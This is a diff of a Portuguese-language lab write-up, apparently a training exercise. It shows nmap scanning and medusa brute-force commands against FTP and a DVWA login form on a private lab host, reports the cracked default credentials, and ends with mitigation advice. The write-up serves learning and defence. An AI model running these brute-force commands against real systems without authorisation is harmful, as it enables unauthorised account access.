@@ -14,12 +14,12 @@ enum4linux e smbclient
 
 ### Etapas Executadas
 ### 1. Enumeração
-Foi usado o NMAP, foi usado o comando nmap -sV -p 21,22,80,445,139 192.168.56.102, o comando -p foi usado para especificar quais portas serão escaneadas (ftp,smb,ssh, etc..), se ela está aberta e o -sV mostra qual a versão do serviço que esta sendo executado nela. Foi usado apenas nessas portas pois elas são as mais comuns para serem usadas em certos serviços.
+Foi usado o NMAP, foi usado o comando nmap ```bash -sV -p 21,22,80,445,139 192.168.56.102```, o comando -p foi usado para especificar quais portas serão escaneadas (ftp,smb,ssh, etc..), se ela está aberta e o -sV mostra qual a versão do serviço que esta sendo executado nela. Foi usado apenas nessas portas pois elas são as mais comuns para serem usadas em certos serviços.
 
 ### 2. Ataque de brute force FTP, SMB e Formulário Web
 ### 2.1 - FTP : 
 Criado uma wordlist simples de usuários e senhas através dos comandos seguintes comandos,
-echo -e "user\nmsfadmin\nadmin\nroot" > users.txt - para criar uma lista de usuários.
+```bash echo -e "user\nmsfadmin\nadmin\nroot" > users.txt```- para criar uma lista de usuários.
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt - para criar uma lista de senhas.
 
 Após criar a wordlist a ser usada no ataque, podemos rodar o medusa com o seguinte comando :
@@ -30,10 +30,12 @@ Flags : -h especifica o ip do alvo, -U para informar a a lista de usuários, -P 
 Formulário a ser atacado : https://192.168.56.102/dvwa/login.php
 Analise do formulário : campo de login, senha e botão de login. Usando o inspecionar do navegador Firefox, na aba network, percebemos que ao inserir um usuário e senha aleatório, o nevegador retorna usuário, password e login failed.
 Usando a mesmo wordlist do ataque FTP, rodamos o seguinte comando :
+```bash
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \
 -m PAGE:'/dvwa/login.php' \
 -m FORM:'username=^USER^&password=^PASS^&Login=Login' \ 
 -m 'FAIL=Login failed' -t 6
+```
 Flags : -h especifica o ip do alvo, -U para informar a a lista de usuários, -P para informar a lista de senhas, -M para indicar o serviço a ser atacado, -t 6 para rodar 6 threads simultaneamente, -m especifica parâmetros especificos do modulo.
 Após rodar o comando ele retorna o usuário : admin e senha : password, com isso conseguimos acessar o formulário web.
 
@@ -49,9 +51,9 @@ Para validar podemos rodar o seguinte comando : smbclient -L //192.168.56.102 -U
 
 
 ## Como se Proteger (Mitigação)
-1° - Fechar portas de serviços que não estão sendo usados.
-2° - Politicas de acesso minimo.
-3° - Uma politica forte para a criação de senhas.
-4° - Limites de login por IP
-5° - Autenticação Multifator
-6° - Monitoramento inteligente
+- 1° - Fechar portas de serviços que não estão sendo usados.
+- 2° - Politicas de acesso minimo.
+- 3° - Uma politica forte para a criação de senhas.
+- 4° - Limites de login por IP
+- 5° - Autenticação Multifator
+- 6° - Monitoramento inteligente
